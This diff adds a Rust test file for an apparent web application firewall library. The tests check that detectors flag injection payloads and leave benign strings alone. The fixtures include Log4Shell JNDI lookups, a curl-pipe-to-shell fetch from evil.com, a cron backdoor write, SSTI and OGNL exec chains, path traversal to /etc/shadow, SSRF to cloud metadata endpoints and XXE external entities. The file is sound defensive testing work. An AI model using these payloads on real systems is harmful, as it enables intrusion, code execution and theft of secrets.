@@ -1,0 +1,593 @@
+use std::time::Instant;
+use wafi_semantic::decode::{DecodeConfig, DecodeStep, decode_variants};
+use wafi_semantic::profile::ByteProfile;
+use wafi_semantic::{Config, Engine, Language, LanguageSet, Tier, analyser};
+
+fn assert_detects(lang: Language, cases: &[(&str, Tier, &str)]) {
+    let a = analyser(lang);
+    let mut wrong = Vec::new();
+    for &(input, want_tier, want_construct) in cases {
+        let profile = ByteProfile::of(input.as_bytes());
+        if !a.maybe_matches(&profile) {
+            wrong.push(format!(
+                "[{lang:?}] prefilter rejected positive case {input:?}"
+            ));
+            continue;
+        }
+        let got = a.detect(input.as_bytes());
+        let ok = got
+            .as_ref()
+            .is_some_and(|f| f.tier == want_tier && f.construct == want_construct);
+        if !ok {
+            wrong.push(format!(
+                "[{lang:?}] {input:?}: want {want_tier:?} {want_construct}, got {got:?}"
+            ));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+fn assert_benign(lang: Language, cases: &[&str]) {
+    let a = analyser(lang);
+    let mut wrong = Vec::new();
+    for &input in cases {
+        let got = a.detect(input.as_bytes());
+        if got.as_ref().is_some_and(|f| f.tier >= Tier::Medium) {
+            wrong.push(format!("[{lang:?}] false positive on {input:?}: {got:?}"));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+#[test]
+fn lookup_log4j_el_spel_ognl() {
+    assert_detects(
+        Language::Lookup,
+        &[
+            ("${jndi:ldap://evil.com/a}", Tier::High, "lookup.jndi"),
+            ("${jndi:rmi://1.2.3.4:1099/obj}", Tier::High, "lookup.jndi"),
+            (
+                "${${lower:j}ndi:${lower:l}${lower:d}a${lower:p}://evil.com/x}",
+                Tier::High,
+                "lookup.jndi",
+            ),
+            (
+                "${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://evil.com/a}",
+                Tier::High,
+                "lookup.jndi",
+            ),
+            (
+                "${${env:NO_SUCH:-j}ndi:dns://evil.com}",
+                Tier::High,
+                "lookup.jndi",
+            ),
+            (
+                "${base64:JHtqbmRpOmxkYXA6Ly9ldmlsLmNvbS9hfQ==}",
+                Tier::High,
+                "lookup.jndi",
+            ),
+            (
+                "#{T(java.lang.Runtime).getRuntime().exec('id')}",
+                Tier::High,
+                "lookup.code_exec",
+            ),
+            (
+                "%{#_memberAccess['allowStaticMethodAccess']=true,@java.lang.Runtime@getRuntime().exec('id')}",
+                Tier::High,
+                "lookup.code_exec",
+            ),
+            (
+                "${''.getClass().forName('java.lang.Runtime')}",
+                Tier::High,
+                "lookup.code_exec",
+            ),
+            ("${jndi:unknown_proto}", Tier::Medium, "lookup.jndi"),
+            (
+                "${${lower:a}${upper:b}foo}",
+                Tier::Medium,
+                "lookup.obfuscated",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Lookup,
+        &[
+            "${HOME}/bin",
+            "Hello ${user.name}, welcome!",
+            "price is ${amount}",
+            "#{section_id}",
+            "plain text with {braces}",
+            "100% {done}",
+        ],
+    );
+}
+
+#[test]
+fn path_traversal_and_sensitive_files() {
+    assert_detects(
+        Language::Path,
+        &[
+            ("../../etc/passwd", Tier::High, "path.traversal_sensitive"),
+            (
+                "..\\..\\..\\Windows\\win.ini",
+                Tier::High,
+                "path.traversal_sensitive",
+            ),
+            (
+                "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+                Tier::High,
+                "path.traversal_sensitive",
+            ),
+            (
+                "%252e%252e%252f%252e%252e%252fetc%252fshadow",
+                Tier::High,
+                "path.traversal_sensitive",
+            ),
+            (
+                "..%c0%af..%c0%afetc%c0%afpasswd",
+                Tier::High,
+                "path.overlong_encoding",
+            ),
+            ("/etc/passwd", Tier::High, "path.sensitive_file"),
+            ("/proc/self/environ", Tier::High, "path.sensitive_file"),
+            ("/app/.git/config", Tier::High, "path.sensitive_file"),
+            ("../../../secret.txt", Tier::Medium, "path.traversal"),
+            ("%2e%2e%2fconfig.yaml", Tier::Medium, "path.traversal"),
+            ("..\\secret.txt", Tier::Medium, "path.traversal"),
+            ("../page.html\0.png", Tier::Medium, "path.traversal"),
+        ],
+    );
+    assert_benign(
+        Language::Path,
+        &[
+            "/api/v1/users/123",
+            "images/avatar.png",
+            "../images/logo.png",
+            "v1.2.3/release-notes.md",
+            "a/b/../c/file.txt",
+            "hello world ... really!",
+            "user@example.com",
+        ],
+    );
+}
+
+#[test]
+fn xss_html_attr_url_and_js() {
+    assert_detects(
+        Language::Xss,
+        &[
+            ("<script>alert(1)</script>", Tier::High, "xss.script_tag"),
+            (
+                "<script src=https://evil.com/x.js></script>",
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (
+                "<img src=x onerror=alert(1)>",
+                Tier::High,
+                "xss.event_handler",
+            ),
+            ("<svg/onload=alert`1`>", Tier::High, "xss.event_handler"),
+            (
+                "<a href=\"javascript:alert(1)\">click</a>",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                "<a href=\"java\tscript:alert(1)\">click</a>",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                "javascript:alert(document.cookie)",
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                "data:text/html,<script>alert(1)</script>",
+                Tier::High,
+                "xss.data_uri",
+            ),
+            (
+                "\" onfocus=alert(1) autofocus x=\"",
+                Tier::High,
+                "xss.attr_breakout",
+            ),
+            ("';alert(1)//", Tier::High, "xss.js_breakout"),
+            ("${alert(1)}", Tier::High, "xss.js_breakout"),
+            (
+                "<iframe srcdoc=\"<script>alert(1)</script>\">",
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (
+                "<div style=\"width:expression(alert(1))\">",
+                Tier::High,
+                "xss.css_expression",
+            ),
+            (
+                "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">",
+                Tier::High,
+                "xss.meta_refresh",
+            ),
+            (
+                "<iframe src=https://example.com>",
+                Tier::Medium,
+                "xss.dangerous_tag",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Xss,
+        &[
+            "Hello, world!",
+            "3 < 5 and 7 > 2",
+            "Use <div> and <span> for layout",
+            "std::vector<int> items;",
+            "Contact <alice@example.com>",
+            "https://example.com/search?q=1&page=2",
+            "O'Brien's shop",
+            "if (x == 1) { return y; }",
+            "online=true&only=1",
+        ],
+    );
+}
+
+#[test]
+fn shell_rce_posix_cmd_powershell() {
+    assert_detects(
+        Language::Shell,
+        &[
+            ("; cat /etc/passwd", Tier::High, "shell.command_chain"),
+            ("127.0.0.1 && whoami", Tier::High, "shell.command_chain"),
+            (
+                "| curl https://evil.com/s.sh | sh",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            (
+                "$(cat /etc/passwd)",
+                Tier::High,
+                "shell.command_substitution",
+            ),
+            ("`whoami`", Tier::High, "shell.command_substitution"),
+            ("; `whoami`", Tier::High, "shell.command_substitution"),
+            ("'; /bin/sh -c 'id' #", Tier::High, "shell.command_chain"),
+            (
+                "; c'a't${IFS}/etc/passwd",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            ("| w\\hoami", Tier::High, "shell.command_chain"),
+            (
+                "powershell -nop -enc SQBFAFgA",
+                Tier::High,
+                "shell.powershell",
+            ),
+            ("cmd.exe /c whoami", Tier::High, "shell.command_chain"),
+            (
+                "echo pwn > /etc/cron.d/backdoor",
+                Tier::High,
+                "shell.redirection",
+            ),
+            ("; id", Tier::Medium, "shell.command_fragment"),
+        ],
+    );
+    assert_benign(
+        Language::Shell,
+        &[
+            "hello world",
+            "apples; oranges; bananas",
+            "price=10&currency=USD",
+            "Tom & Jerry",
+            "item1 | item2",
+            "First line\nSecond line of a normal message",
+            "Search for cat photos online",
+            "My id is 12345",
+        ],
+    );
+}
+
+#[test]
+fn template_ssti() {
+    assert_detects(
+        Language::Template,
+        &[
+            (
+                "{{''.__class__.__mro__[1].__subclasses__()}}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}",
+                Tier::High,
+                "template.directive_exec",
+            ),
+            ("<%= system('id') %>", Tier::High, "template.gadget_chain"),
+            (
+                "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            ("{{7*7}}", Tier::Medium, "template.probe"),
+            ("{{7*'7'}}", Tier::Medium, "template.probe"),
+            ("<%= 7*7 %>", Tier::Medium, "template.probe"),
+        ],
+    );
+    assert_benign(
+        Language::Template,
+        &[
+            "Hello {{username}}!",
+            "{ \"count\": 42 }",
+            "Use ${HOME} for your home directory",
+            "7 * 7 = 49",
+            "50% off today",
+        ],
+    );
+}
+
+#[test]
+fn nosql_operator_injection() {
+    assert_detects(
+        Language::NoSql,
+        &[
+            (r#"{"$ne": ""}"#, Tier::High, "nosql.operator_injection"),
+            (r#"{"$gt": ""}"#, Tier::High, "nosql.operator_injection"),
+            (
+                r#"{"$where": "this.password.length > 0"}"#,
+                Tier::High,
+                "nosql.code_exec",
+            ),
+            ("password[$ne]", Tier::High, "nosql.operator_injection"),
+            ("username[$regex]", Tier::High, "nosql.operator_injection"),
+            ("filter[$where]", Tier::High, "nosql.code_exec"),
+            ("$where", Tier::High, "nosql.code_exec"),
+            ("$ne", Tier::Medium, "nosql.operator_key"),
+        ],
+    );
+    assert_benign(
+        Language::NoSql,
+        &[
+            "The total is $100",
+            r#"{"price": "$25.00", "currency": "USD"}"#,
+            "Set $HOME and $PATH",
+            "username=alice",
+        ],
+    );
+}
+
+#[test]
+fn ssrf_urls_and_ip_spellings() {
+    assert_detects(
+        Language::Ssrf,
+        &[
+            (
+                "http://169.254.169.254/latest/meta-data/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "http://metadata.google.internal/computeMetadata/v1/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "http://[::ffff:169.254.169.254]/latest/meta-data/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            ("http://127.0.0.1:8080/admin", Tier::High, "ssrf.loopback"),
+            ("http://localhost/internal", Tier::High, "ssrf.loopback"),
+            ("http://2130706433/admin", Tier::High, "ssrf.loopback"),
+            ("http://0177.0.0.1/admin", Tier::High, "ssrf.loopback"),
+            ("http://0x7f000001/admin", Tier::High, "ssrf.loopback"),
+            ("http://127.1/admin", Tier::High, "ssrf.loopback"),
+            ("http://[::1]:8080/", Tier::High, "ssrf.loopback"),
+            ("http://[::ffff:127.0.0.1]/", Tier::High, "ssrf.loopback"),
+            (
+                "http://public.example.com@169.254.169.254/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "gopher://127.0.0.1:6379/_INFO",
+                Tier::High,
+                "ssrf.dangerous_scheme",
+            ),
+            ("file:///etc/passwd", Tier::High, "ssrf.dangerous_scheme"),
+            (
+                "dict://127.0.0.1:11211/stat",
+                Tier::High,
+                "ssrf.dangerous_scheme",
+            ),
+            (
+                "http://10.0.0.5/secret",
+                Tier::Medium,
+                "ssrf.private_network",
+            ),
+            (
+                "http://192.168.1.1/router",
+                Tier::Medium,
+                "ssrf.private_network",
+            ),
+            (
+                "http://172.16.0.10/api",
+                Tier::Medium,
+                "ssrf.private_network",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Ssrf,
+        &[
+            "https://example.com/api/v1/items",
+            "https://github.com/huangyingting/wafi",
+            "http://8.8.8.8/dns",
+            "http://172.32.0.1/public",
+            "just some text with a colon: and a slash / here",
+        ],
+    );
+}
+
+#[test]
+fn xml_xxe_xinclude_and_billion_laughs() {
+    assert_detects(
+        Language::Xml,
+        &[
+            (
+                r#"<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><foo>&xxe;</foo>"#,
+                Tier::High,
+                "xml.xxe_external_entity",
+            ),
+            (
+                r#"<!DOCTYPE foo [ <!ENTITY % dtd SYSTEM "http://evil.com/evil.dtd"> %dtd; ]>"#,
+                Tier::High,
+                "xml.xxe_external_entity",
+            ),
+            (
+                r#"<!DOCTYPE foo SYSTEM "http://evil.com/evil.dtd"><foo/>"#,
+                Tier::High,
+                "xml.xxe_external_dtd",
+            ),
+            (
+                r#"<root xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></root>"#,
+                Tier::High,
+                "xml.xinclude",
+            ),
+            (
+                r#"<!DOCTYPE lolz [<!ENTITY a "lol"><!ENTITY b "&a;&a;&a;"><!ENTITY c "&b;&b;&b;">]><x>&c;</x>"#,
+                Tier::High,
+                "xml.entity_expansion",
+            ),
+            (
+                r#"<!DOCTYPE foo [ <!ENTITY x "bar"> ]><foo>&x;</foo>"#,
+                Tier::Medium,
+                "xml.doctype_internal_subset",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Xml,
+        &[
+            r#"<?xml version="1.0"?><user><name>Alice</name></user>"#,
+            "<!DOCTYPE html><html><body>Hello</body></html>",
+            r#"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">"#,
+            "<!-- <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> -->",
+        ],
+    );
+}
+
+#[test]
+fn bounded_decoding_and_engine_pipeline() {
+    // Double URL-encoded XSS caught when decode is enabled.
+    let raw_engine = Engine::default();
+    let decode_engine = Engine::new(Config::default().with_decode());
+
+    let double_url_xss = b"%253Cscript%253Ealert(1)%253C%252Fscript%253E";
+    assert!(raw_engine.detect(double_url_xss).is_none());
+    let f = decode_engine
+        .detect(double_url_xss)
+        .expect("double URL XSS must be detected");
+    assert_eq!(f.language, Language::Xss);
+    assert_eq!(f.finding.tier, Tier::High);
+    assert_eq!(f.decode_path, vec![DecodeStep::Url, DecodeStep::Url]);
+
+    // Base64-encoded SQLi caught with decode enabled.
+    // "1' OR '1'='1' -- " -> MScgT1IgJzEnPScxJyAtLSA=
+    let b64_sqli = b"MScgT1IgJzEnPScxJyAtLSA=";
+    assert!(raw_engine.detect(b64_sqli).is_none());
+    let f = decode_engine
+        .detect(b64_sqli)
+        .expect("base64 SQLi must be detected");
+    assert_eq!(f.language, Language::Sql);
+    assert_eq!(f.finding.tier, Tier::High);
+    assert_eq!(f.decode_path, vec![DecodeStep::Base64]);
+
+    // HTML-entity-encoded XSS caught with decode enabled.
+    let html_xss = b"&lt;img src=x onerror=alert(1)&gt;";
+    let f = decode_engine
+        .detect(html_xss)
+        .expect("HTML entity XSS must be detected");
+    assert_eq!(f.language, Language::Xss);
+    assert_eq!(f.finding.tier, Tier::High);
+    assert_eq!(f.decode_path, vec![DecodeStep::HtmlEntity]);
+
+    // LanguageSet filtering works.
+    let sql_only =
+        Engine::new(Config::default().with_languages(LanguageSet::single(Language::Sql)));
+    assert!(sql_only.detect(b"<script>alert(1)</script>").is_none());
+    assert!(sql_only.detect(b"1' OR '1'='1' -- ").is_some());
+
+    // Multi-language analyze returns findings across multiple languages on polyglots.
+    let polyglot = b"1' OR 1=1 -- <script>alert(1)</script>";
+    let findings = raw_engine.analyze(polyglot);
+    assert!(findings.iter().any(|f| f.language == Language::Sql));
+    assert!(findings.iter().any(|f| f.language == Language::Xss));
+
+    // Decoder respects strict variant/depth budgets.
+    let tiny = DecodeConfig {
+        max_depth: 2,
+        max_variants: 2,
+        ..DecodeConfig::default()
+    };
+    let res = decode_variants(b"%2525253Cscript%2525253E&lt;a&gt;\\x3c", &tiny);
+    assert!(res.variants.len() <= 2);
+}
+
+#[test]
+fn all_analysers_safe_on_2mib_stack_and_bounded_linear() {
+    let hostile_inputs: Vec<Vec<u8>> = vec![
+        b"${".repeat(25_000),
+        b"(".repeat(25_000),
+        b"../".repeat(25_000),
+        b"<img onerror=".repeat(5_000),
+        b"a; ".repeat(15_000),
+        b"$(".repeat(20_000),
+        b"{{".repeat(25_000),
+        b"{\"$ne\":".repeat(10_000),
+        b"http://".repeat(5_000),
+        b"<!ENTITY a \"b\">".repeat(5_000),
+        b"%25".repeat(20_000),
+    ];
+
+    let handle = std::thread::Builder::new()
+        .stack_size(2 * 1024 * 1024)
+        .spawn(move || {
+            let engine = Engine::new(Config::default().with_decode());
+            let start = Instant::now();
+            for input in &hostile_inputs {
+                for &lang in &Language::ALL {
+                    let _ = analyser(lang).detect(input);
+                }
+                let _ = engine.detect(input);
+            }
+            assert!(
+                start.elapsed().as_millis() < 1000,
+                "hostile batch took {:?}",
+                start.elapsed()
+            );
+        })
+        .expect("spawn 2 MiB stack thread");
+    handle.join().expect("2 MiB stack thread must not overflow");
+}
+
+#[test]
+fn all_analysers_handle_arbitrary_bytes_without_panic() {
+    let mut state = 0x51a7_cafe_1234_5678u64;
+    let mut next = || {
+        state = state.wrapping_mul(6364136223846793005).wrapping_add(1);
+        (state >> 32) as u8
+    };
+    let engine = Engine::new(Config::default().with_decode());
+    for len in [0usize, 1, 2, 3, 7, 16, 64, 256, 1024] {
+        for _ in 0..40 {
+            let buf: Vec<u8> = (0..len).map(|_| next()).collect();
+            let _ = engine.analyze(&buf);
+        }
+    }
+}
